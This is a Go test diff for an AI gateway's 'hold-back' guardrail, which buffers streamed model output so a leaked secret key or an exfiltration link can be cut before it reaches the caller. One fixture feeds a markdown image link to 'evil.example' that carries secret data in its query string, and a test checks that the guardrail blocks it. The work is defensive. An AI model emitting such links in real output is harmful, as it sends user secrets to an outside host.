@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
+	"strconv"
 	"strings"
 	"sync"
 	"testing"
@@ -23,9 +24,10 @@ import (
 type secProvider struct {
 	mu     sync.Mutex
 	bodies []string
-	answer string // the text of a non-stream answer
-	stream string // the text of a stream answer
-	raw    string // when set, the whole JSON body of a non-stream answer (tool calls)
+	answer string   // the text of a non-stream answer
+	stream string   // the text of a stream answer
+	parts  []string // when set, the stream answer is these text pieces, one chunk each
+	raw    string   // when set, the whole JSON body of a non-stream answer (tool calls)
 }
 
 func (p *secProvider) Name() string { return "openai" }
@@ -43,8 +45,16 @@ func (p *secProvider) ChatStream(ctx context.Context, c providers.ChatCall) (pro
 	p.mu.Lock()
 	p.bodies = append(p.bodies, string(c.Req.Body(c.Route.ProviderModelID)))
 	p.mu.Unlock()
-	st := newFakeStream(ck(`{"choices":[{"delta":{"role":"assistant","content":""},"finish_reason":null}]}`),
-		ck(`{"choices":[{"delta":{"content":"`+p.stream+`"},"finish_reason":null}]}`), ck(`{"choices":[{"delta":{},"finish_reason":"stop"}]}`), usageCk(10, 5, true))
+	pieces := p.parts
+	if len(pieces) == 0 {
+		pieces = []string{p.stream}
+	}
+	cks := []streamItem{ck(`{"choices":[{"delta":{"role":"assistant","content":""},"finish_reason":null}]}`)}
+	for _, t := range pieces {
+		cks = append(cks, ck(`{"choices":[{"delta":{"content":"`+t+`"},"finish_reason":null}]}`))
+	}
+	cks = append(cks, ck(`{"choices":[{"delta":{},"finish_reason":"stop"}]}`), usageCk(10, 5, true))
+	st := newFakeStream(cks...)
 	st.ctx = ctx
 	return st, nil
 }
@@ -1068,5 +1078,111 @@ func TestAgentStreamsAreOnlyWatched(t *testing.T) {
 	}
 	if ev := pub.waitFor(t, 1)[0]; ev.Guardrail != "exfiltration" || ev.Action != "flag" || ev.Stage != "out" {
 		t.Fatalf("a stream finding is a watch finding whatever the mode: %+v", ev)
+	}
+}
+
+// ---------------------------------------------------------------- streaming hold-back (G12)
+
+func holdPolicy(on bool, g map[string]keystore.GuardrailPolicy) *keystore.SecurityPolicy {
+	p := policy(g)
+	p.HoldBack = on
+	return p
+}
+
+func streamReq(path string) (string, string) {
+	if path == "/v1/messages" {
+		return path, `{"model":"gpt-x","max_tokens":100,"stream":true,"messages":[{"role":"user","content":"hi"}]}`
+	}
+	if path == "/v1/responses" {
+		return path, `{"model":"gpt-x","stream":true,"input":"hi"}`
+	}
+	return path, `{"model":"gpt-x","stream":true,"messages":[{"role":"user","content":"hi"}]}`
+}
+
+func TestHoldBackCutsAStreamWithASecretAndNeverShowsIt(t *testing.T) {
+	pad := strings.Repeat("word ", 130) // more than one window
+	for _, path := range []string{"/v1/chat/completions", "/v1/messages", "/v1/responses"} {
+		e, sp, sink, pub := secEnv(t, holdPolicy(true, map[string]keystore.GuardrailPolicy{"secrets": gp("block", "out")}), "x")
+		sp.parts = []string{pad, pad, pad, "here is a key ", secretKey[:14], secretKey[14:], " and more words ", pad, pad}
+		pth, body := streamReq(path)
+		rec := call(e.h, "POST", pth, body, nil, "")
+		out := rec.Body.String()
+		if rec.Code != 200 || strings.Contains(out, secretKey) || strings.Contains(out, secretKey[:14]) {
+			t.Fatalf("%s: the secret must never reach the caller, even split over two chunks: %d %s", path, rec.Code, out)
+		}
+		wantCode := "blocked_by_security_policy"
+		if path == "/v1/messages" {
+			wantCode = `"type":"error"` // Anthropic's error event has no code field
+		}
+		if path == "/v1/responses" {
+			wantCode = "response.failed"
+		}
+		if !strings.Contains(out, wantCode) || !strings.Contains(out, "secrets (secret)") || strings.Contains(out, "[DONE]") || strings.Contains(out, "message_stop") || strings.Contains(out, "response.completed") {
+			t.Fatalf("%s: the caller gets one clear error event and no normal ending: %s", path, out)
+		}
+		if !strings.Contains(out, "word word") {
+			t.Fatalf("%s: text from before the finding was already released: %s", path, out)
+		}
+		ev := pub.waitFor(t, 1)[0]
+		if ev.Guardrail != "secrets" || ev.Action != "block" || ev.Stage != "out" {
+			t.Fatalf("%s: %+v", path, ev)
+		}
+		if r := sink.all()[0]; r.ErrorCode != "blocked_by_security_policy" || r.Outcome != "blocked" || r.GuardrailFlags != "secrets:block:out" {
+			t.Fatalf("%s: the log says what happened: %+v", path, r)
+		}
+	}
+}
+
+func TestHoldBackLetsACleanStreamThroughCompleteAndInOrder(t *testing.T) {
+	e, sp, _, pub := secEnv(t, holdPolicy(true, map[string]keystore.GuardrailPolicy{"secrets": gp("block", "out"), "tool_abuse": gp("block", "out")}), "x")
+	var want []string
+	for i := 0; i < 40; i++ {
+		want = append(want, "piece"+strconv.Itoa(i)+" "+strings.Repeat("x", 30))
+	}
+	sp.parts = want
+	rec := call(e.h, "POST", "/v1/chat/completions", `{"model":"gpt-x","stream":true,"messages":[{"role":"user","content":"hi"}]}`, nil, "")
+	out := rec.Body.String()
+	last := -1
+	for i, w := range want {
+		at := strings.Index(out, w[:len("piece")+len(strconv.Itoa(i))+1])
+		if at < 0 || at < last {
+			t.Fatalf("piece %d is missing or out of order", i)
+		}
+		last = at
+	}
+	if !strings.HasSuffix(strings.TrimSpace(out), "[DONE]") || strings.Contains(out, "blocked_by_security_policy") {
+		t.Fatalf("a clean stream ends normally: %s", out[len(out)-200:])
+	}
+	time.Sleep(100 * time.Millisecond)
+	if len(pub.all()) != 0 {
+		t.Fatalf("%v", pub.all())
+	}
+}
+
+func TestHoldBackOnlyWhenTheSwitchIsOnAndSomethingRefuses(t *testing.T) {
+	leak := []string{"my key " + secretKey}
+	for name, p := range map[string]*keystore.SecurityPolicy{
+		"switch off":       holdPolicy(false, map[string]keystore.GuardrailPolicy{"secrets": gp("block", "out")}),
+		"only watching":    holdPolicy(true, map[string]keystore.GuardrailPolicy{"secrets": gp("flag", "out")}),
+		"only the prompts": holdPolicy(true, map[string]keystore.GuardrailPolicy{"secrets": gp("block", "in")}),
+	} {
+		e, sp, _, _ := secEnv(t, p, "x")
+		sp.parts = leak
+		rec := call(e.h, "POST", "/v1/chat/completions", `{"model":"gpt-x","stream":true,"messages":[{"role":"user","content":"hi"}]}`, nil, "")
+		if !strings.Contains(rec.Body.String(), secretKey) || !strings.Contains(rec.Body.String(), "[DONE]") {
+			t.Fatalf("%s: the stream is delivered as it is: %s", name, rec.Body)
+		}
+	}
+}
+
+func TestHoldBackCutsADangerousToolCallAndAnImageToAStranger(t *testing.T) {
+	e, sp, _, pub := secEnv(t, holdPolicy(true, map[string]keystore.GuardrailPolicy{"exfiltration": gp("block", "out")}), "x")
+	sp.parts = []string{"Done. ![x](https://evil.example/p.png?d=", "SECRET)"}
+	rec := call(e.h, "POST", "/v1/chat/completions", `{"model":"gpt-x","stream":true,"messages":[{"role":"user","content":"hi"}]}`, nil, "")
+	if strings.Contains(rec.Body.String(), "evil.example") || !strings.Contains(rec.Body.String(), "data leaving through links (image)") {
+		t.Fatalf("%s", rec.Body)
+	}
+	if ev := pub.waitFor(t, 1)[0]; ev.Guardrail != "exfiltration" || ev.Action != "block" {
+		t.Fatalf("%+v", ev)
 	}
 }
